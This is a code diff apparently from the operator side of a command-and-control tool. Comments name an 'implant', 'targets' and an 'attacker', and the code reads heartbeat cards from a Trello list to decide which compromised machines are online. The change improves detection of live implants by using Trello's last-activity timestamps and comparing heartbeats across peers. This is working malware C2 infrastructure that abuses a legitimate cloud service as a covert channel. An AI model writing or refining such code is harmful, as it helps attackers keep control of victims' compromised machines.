@@ -149,7 +149,8 @@ void DiscoverExistingTargets() {
     auto ids   = JsonExtractArrayStrings(listsJson, "id");
     auto names = JsonExtractArrayStrings(listsJson, "name");
 
-    std::string statusListPath = "/1/lists/" + STATUS_LIST_ID + "/cards?filter=open&fields=name,desc";
+    std::string statusListPath = "/1/lists/" + STATUS_LIST_ID +
+        "/cards?filter=open&fields=name,desc,dateLastActivity";
     std::wstring wStatusListPath = BuildPath(statusListPath);
     std::string statusCardsJson = HttpGet(L"api.trello.com", wStatusListPath.c_str());
 
@@ -162,31 +163,53 @@ void DiscoverExistingTargets() {
     if (!statusCardsJson.empty()) {
         auto statusCardNames = JsonExtractArrayStrings(statusCardsJson, "name");
         auto statusCardDescs = JsonExtractArrayStrings(statusCardsJson, "desc");
+        auto statusCardActivities = JsonExtractArrayStrings(statusCardsJson, "dateLastActivity");
 
-        time_t now = time(nullptr);
+        std::vector<time_t> heartbeatTimes(statusCardNames.size(), 0);
+        time_t newestHeartbeat = 0;
         for (size_t i = 0; i < statusCardNames.size(); ++i) {
             time_t heartbeatTime = 0;
-            if (i < statusCardDescs.size() && !statusCardDescs[i].empty()) {
+
+            // Prefer Trello's last-activity time (when the heartbeat PUT arrived).
+            // The desc value is the implant's own clock; a VM that is a few minutes
+            // ahead of this machine makes a dead target look still within timeout.
+            if (i < statusCardActivities.size() && !statusCardActivities[i].empty()) {
+                heartbeatTime = ParseTrelloDate(statusCardActivities[i]);
+            }
+            if (heartbeatTime == 0 && i < statusCardDescs.size() && !statusCardDescs[i].empty()) {
                 try {
-                    heartbeatTime = std::stoll(statusCardDescs[i]);
+                    heartbeatTime = static_cast<time_t>(std::stoll(statusCardDescs[i]));
                 } catch (...) {
                     heartbeatTime = 0;
                 }
             }
+            heartbeatTimes[i] = heartbeatTime;
+            if (heartbeatTime > newestHeartbeat) {
+                newestHeartbeat = heartbeatTime;
+            }
+        }
 
-            std::string targetKey = statusCardNames[i];
+        time_t now = time(nullptr);
+        for (size_t i = 0; i < statusCardNames.size(); ++i) {
+            time_t heartbeatTime = heartbeatTimes[i];
             TargetStatus ts;
             if (heartbeatTime == 0) {
                 ts.status = "Offline";
                 ts.lastHeartbeat = "Never";
-            } else if ((now - heartbeatTime) > HEARTBEAT_TIMEOUT) {
-                ts.status = "Offline";
-                ts.lastHeartbeat = FormatUtcTime(heartbeatTime);
             } else {
-                ts.status = "Online";
+                double ageVsNow = difftime(now, heartbeatTime);
+                double ageVsNewest = (newestHeartbeat > 0)
+                    ? difftime(newestHeartbeat, heartbeatTime) : 0;
+                // Offline if stale vs this machine's clock, or vs a fresher peer
+                // (covers attacker clock lagging the VM/Trello).
+                if (ageVsNow > HEARTBEAT_TIMEOUT || ageVsNewest > HEARTBEAT_TIMEOUT) {
+                    ts.status = "Offline";
+                } else {
+                    ts.status = "Online";
+                }
                 ts.lastHeartbeat = FormatUtcTime(heartbeatTime);
             }
-            statusMap[targetKey] = ts;
+            statusMap[statusCardNames[i]] = ts;
         }
     }
 
